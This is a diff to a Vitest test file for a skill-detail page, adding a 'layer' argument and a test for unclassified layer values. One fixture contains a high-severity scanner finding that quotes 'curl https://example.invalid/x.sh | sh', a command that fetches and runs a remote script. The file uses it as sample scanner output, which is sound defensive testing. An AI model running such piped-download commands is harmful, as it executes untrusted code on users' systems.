@@ -22,10 +22,10 @@ const scanHigh: SkillScan = {
   findings: [{ severity: 'high', rule: 'shell-pipe', message: 'curl https://example.invalid/x.sh | sh', file: 'skills/active/demo/scripts/setup.sh', line: 1 }]
 }
 const detail = (scan?: SkillScan): SkillDetail =>
-  ({ name: 'demo', lifecycle: 'in-progress', path: 'skills/active/meta/demo', skill_md: '# Demo\n', ...(scan ? { scan } : {}) })
+  ({ name: 'demo', lifecycle: 'inbox', path: 'skills/active/meta/demo', skill_md: '# Demo\n', ...(scan ? { scan } : {}) })
 
-async function render(scan?: SkillScan, audit?: unknown, installed: string[] = []) {
-  const data = ref({ ...detail(scan), installed_in: installed })
+async function render(scan?: SkillScan, audit?: unknown, installed: string[] = [], layer?: unknown) {
+  const data = ref({ ...detail(scan), installed_in: installed, layer })
   vi.stubGlobal('useLazyFetch', (url: string) => (url === '/api/skill-detail'
     ? { data, pending: ref(false), error: ref(null), refresh() {} }
     : { data: ref(url === '/api/harness-audit' ? audit : null), pending: ref(false), error: ref(null), refresh() {} }))
@@ -89,4 +89,9 @@ it('hides linked metadata targets when the reader falls back to registry install
   const html = await render(undefined, { install_targets: [{ id: 'agents', available: true }, { id: 'pi', available: true, linked_to: 'agents' }], skills: [] }, ['agents', 'pi'])
   expect(html).toContain('aria-label="General agents"')
   expect(html).not.toContain('aria-label="Pi"')
+})
+
+it.each([true, 42, null, 'constructor'])('renders an unclassified source for a raw layer of %j', async (layer) => {
+  const html = await render(undefined, undefined, [], layer)
+  expect(html.match(/>Unclassified source</g)).toHaveLength(2)
 })
